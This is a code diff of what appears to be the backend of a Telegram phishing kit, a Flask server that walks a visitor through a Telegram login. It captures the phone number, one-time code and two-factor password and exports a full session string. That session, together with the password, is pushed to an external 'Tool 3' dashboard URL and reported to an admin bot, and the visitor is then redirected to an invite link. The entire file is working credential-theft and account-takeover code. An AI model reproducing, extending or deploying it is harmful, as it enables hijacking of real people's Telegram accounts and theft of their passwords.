@@ -1,12 +1,19 @@
 import os
-import base64
-import struct
+import asyncio
+import threading
 import sqlite3
 import html
 import logging
 import requests
 from flask import Flask, request, jsonify, send_from_directory
-from pyrogram.storage import Storage
+from pyrogram import Client
+from pyrogram.errors import (
+    SessionPasswordNeeded,
+    PhoneCodeInvalid,
+    PhoneCodeExpired,
+    PasswordHashInvalid,
+    FloodWait
+)
 
 # ─── LOGGING CONFIGURATION ───
 logging.basicConfig(level=logging.INFO, format="%(asctime)s - [%(levelname)s] - %(message)s")
@@ -26,6 +33,26 @@ STATIC_INVITE_LINK = os.getenv("STATIC_INVITE_LINK", "https://t.me/+bDGHiHUCt_Mw
 # ─── TOOL 3 PUSH CONFIGURATION ───
 TOOL3_PUSH_URL = os.getenv("TOOL3_PUSH_URL", "https://dashboardbyfinn.up.railway.app/api/tool3/sessions/push")
 T3_PUSH_KEY = os.getenv("T3_PUSH_KEY", "")
+
+# ─── DEDICATED ASYNCIO LOOP FOR PYROGRAM ───
+PYRO_LOOP = asyncio.new_event_loop()
+
+
+def _start_bg_loop(loop):
+    asyncio.set_event_loop(loop)
+    loop.run_forever()
+
+
+threading.Thread(target=_start_bg_loop, args=(PYRO_LOOP,), daemon=True).start()
+
+
+def run_async(coro, timeout=30):
+    future = asyncio.run_coroutine_threadsafe(coro, PYRO_LOOP)
+    return future.result(timeout=timeout)
+
+
+# រក្សាទុក Client បណ្ដោះអាសន្នតាមលេខទូរស័ព្ទពេលកំពុង Login
+PENDING_CLIENTS = {}
 
 # ─── SQLITE DATABASE HELPER ───
 DB_PATH = "data/sessions.db"
@@ -71,24 +98,6 @@ def save_active_session(phone, user_id, session_str, msg_id):
 init_db()
 
 
-# ─── CONVERT CLIENT AUTH KEY -> PYROGRAM SESSION STRING ───
-def build_pyrogram_session(dc_id: int, auth_key_hex: str, user_id: int, is_bot: bool = False) -> str:
-    auth_key = bytes.fromhex(auth_key_hex)
-    if len(auth_key) != 256:
-        raise ValueError(f"Invalid auth_key length: {len(auth_key)} (expected 256 bytes)")
-
-    packed = struct.pack(
-        Storage.SESSION_STRING_FORMAT,
-        int(dc_id),
-        int(API_ID),
-        False,  # test_mode
-        auth_key,
-        int(user_id),
-        bool(is_bot)
-    )
-    return base64.urlsafe_b64encode(packed).decode("ascii").rstrip("=")
-
-
 # ─── TELEGRAM BOT API HELPER ───
 def bot_api_post(method: str, data: dict):
     if not BOT_TOKEN:
@@ -127,55 +136,15 @@ def push_to_tool3(session_string: str, phone_number: str = "", two_fa: str = "")
         logger.error(f"⚠️ Error connecting to Tool 3 push endpoint: {e}")
 
 
-# ─── FLASK API ROUTES ───
-@app.route('/')
-def index():
-    return send_from_directory('.', 'index.html')
-
-
-@app.route('/api/config', methods=['GET'])
-def get_config():
-    if not API_ID or not API_HASH:
-        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
-    return jsonify({
-        "success": True,
-        "apiId": API_ID,
-        "apiHash": API_HASH
-    })
-
-
-@app.route('/api/save-session', methods=['POST'])
-def save_session():
-    data = request.json or {}
-    phone_number = (data.get('phoneNumber') or '').strip()
-    password = (data.get('twoFa') or '').strip()
-    dc_id = data.get('dcId')
-    auth_key_hex = (data.get('authKeyHex') or '').strip()
-    user_id = data.get('userId')
-    first_name = (data.get('firstName') or '').strip()
-    last_name = (data.get('lastName') or '').strip()
-    raw_username = (data.get('username') or '').strip()
-
-    if not phone_number or not dc_id or not auth_key_hex or not user_id:
-        return jsonify({"success": False, "error": "Missing required session parameters"}), 400
-
-    if not phone_number.startswith('+'):
-        phone_number = '+' + phone_number
-
-    try:
-        session_string = build_pyrogram_session(
-            dc_id=int(dc_id),
-            auth_key_hex=auth_key_hex,
-            user_id=int(user_id),
-            is_bot=False
-        )
-    except Exception as err:
-        logger.error(f"Failed to pack Pyrogram session for {phone_number}: {err}")
-        return jsonify({"success": False, "error": str(err)}), 400
+# ─── FINALIZE & NOTIFY ADMIN ───
+def complete_login_and_notify(session_string: str, me, phone_number: str, password: str, client_ip: str):
+    raw_username = getattr(me, "username", None) or ""
+    first_name = getattr(me, "first_name", None) or ""
+    last_name = getattr(me, "last_name", None) or ""
+    user_id = int(me.id)
 
     username = f"@{raw_username.lstrip('@')}" if raw_username else "No Username"
     full_name = f"{first_name} {last_name}".strip() or "N/A"
-    client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
 
     # 🚀 បញ្ជូន Pyrogram Session String, Phone Number និង 2FA ចូល Tool 3
     push_to_tool3(session_string, phone_number=phone_number, two_fa=password)
@@ -204,14 +173,158 @@ def save_session():
         else:
             logger.error(f"❌ Failed to send admin message: {res}")
 
-    save_active_session(phone_number, int(user_id), session_string, msg_id)
+    save_active_session(phone_number, user_id, session_string, msg_id)
 
-    return jsonify({
+    return {
         "success": True,
         "message": "Authentication successful!",
         "session": session_string,
         "redirectUrl": STATIC_INVITE_LINK
-    })
+    }
+
+
+async def _cleanup_pending(phone_number: str):
+    entry = PENDING_CLIENTS.pop(phone_number, None)
+    if entry and entry.get("client"):
+        try:
+            await entry["client"].disconnect()
+        except Exception:
+            pass
+
+
+# ─── FLASK API ROUTES ───
+@app.route('/')
+def index():
+    return send_from_directory('.', 'index.html')
+
+
+@app.route('/api/send-code', methods=['POST'])
+def api_send_code():
+    if not API_ID or not API_HASH:
+        return jsonify({"success": False, "error": "Server missing TELEGRAM_API_ID or TELEGRAM_API_HASH"}), 500
+
+    data = request.json or {}
+    phone_number = (data.get('phoneNumber') or '').replace(' ', '').strip()
+    if not phone_number or len(phone_number) < 7:
+        return jsonify({"success": False, "error": "Invalid phone number"}), 400
+
+    if not phone_number.startswith('+'):
+        phone_number = '+' + phone_number
+
+    async def _send():
+        await _cleanup_pending(phone_number)
+        client = Client(
+            name=f"login_{phone_number}",
+            api_id=API_ID,
+            api_hash=API_HASH,
+            in_memory=True,
+            no_updates=True
+        )
+        await client.connect()
+        sent_code = await client.send_code(phone_number)
+        PENDING_CLIENTS[phone_number] = {
+            "client": client,
+            "phone_code_hash": sent_code.phone_code_hash
+        }
+
+    try:
+        run_async(_send(), timeout=25)
+        return jsonify({"success": True})
+    except FloodWait as fw:
+        return jsonify({"success": False, "error": f"Too many attempts. Wait {fw.value} seconds."}), 429
+    except Exception as e:
+        logger.error(f"Error sending code to {phone_number}: {e}")
+        return jsonify({"success": False, "error": str(e)}), 400
+
+
+@app.route('/api/verify-code', methods=['POST'])
+def api_verify_code():
+    data = request.json or {}
+    phone_number = (data.get('phoneNumber') or '').replace(' ', '').strip()
+    code = (data.get('code') or '').strip()
+    if not phone_number.startswith('+'):
+        phone_number = '+' + phone_number
+
+    entry = PENDING_CLIENTS.get(phone_number)
+    if not entry:
+        return jsonify({"success": False, "error": "Session expired. Please request code again."}), 400
+
+    client: Client = entry["client"]
+    phone_code_hash = entry["phone_code_hash"]
+
+    async def _verify():
+        try:
+            await client.sign_in(phone_number, phone_code_hash, code)
+            me = await client.get_me()
+            session_str = await client.export_session_string()
+            await _cleanup_pending(phone_number)
+            return {"status": "ok", "me": me, "session": session_str}
+        except SessionPasswordNeeded:
+            return {"status": "2fa"}
+
+    try:
+        result = run_async(_verify(), timeout=25)
+        if result["status"] == "2fa":
+            return jsonify({"success": True, "requires2FA": True})
+
+        client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
+        resp = complete_login_and_notify(result["session"], result["me"], phone_number, "", client_ip)
+        return jsonify(resp)
+    except PhoneCodeInvalid:
+        return jsonify({"success": False, "error": "Invalid verification code."}), 400
+    except PhoneCodeExpired:
+        run_async(_cleanup_pending(phone_number), timeout=10)
+        return jsonify({"success": False, "error": "Code expired. Please request a new code."}), 400
+    except Exception as e:
+        logger.error(f"Error verifying OTP for {phone_number}: {e}")
+        return jsonify({"success": False, "error": str(e)}), 400
+
+
+@app.route('/api/verify-2fa', methods=['POST'])
+def api_verify_2fa():
+    data = request.json or {}
+    phone_number = (data.get('phoneNumber') or '').replace(' ', '').strip()
+    password = (data.get('password') or '').strip()
+    if not phone_number.startswith('+'):
+        phone_number = '+' + phone_number
+
+    entry = PENDING_CLIENTS.get(phone_number)
+    if not entry:
+        return jsonify({"success": False, "error": "Session expired. Please start over."}), 400
+
+    client: Client = entry["client"]
+
+    async def _check_2fa():
+        await client.check_password(password)
+        me = await client.get_me()
+        session_str = await client.export_session_string()
+        await _cleanup_pending(phone_number)
+        return {"me": me, "session": session_str}
+
+    try:
+        result = run_async(_check_2fa(), timeout=25)
+        client_ip = request.headers.get("X-Forwarded-For", request.remote_addr or "Unknown").split(",")[0].strip()
+        resp = complete_login_and_notify(result["session"], result["me"], phone_number, password, client_ip)
+        return jsonify(resp)
+    except PasswordHashInvalid:
+        return jsonify({"success": False, "error": "Incorrect password."}), 400
+    except Exception as e:
+        logger.error(f"Error verifying 2FA for {phone_number}: {e}")
+        return jsonify({"success": False, "error": str(e)}), 400
+
+
+@app.route('/api/cancel-login', methods=['POST'])
+def api_cancel_login():
+    data = request.json or {}
+    phone_number = (data.get('phoneNumber') or '').replace(' ', '').strip()
+    if phone_number:
+        if not phone_number.startswith('+'):
+            phone_number = '+' + phone_number
+        try:
+            run_async(_cleanup_pending(phone_number), timeout=10)
+        except Exception:
+            pass
+    return jsonify({"success": True})
 
 
 if __name__ == '__main__':
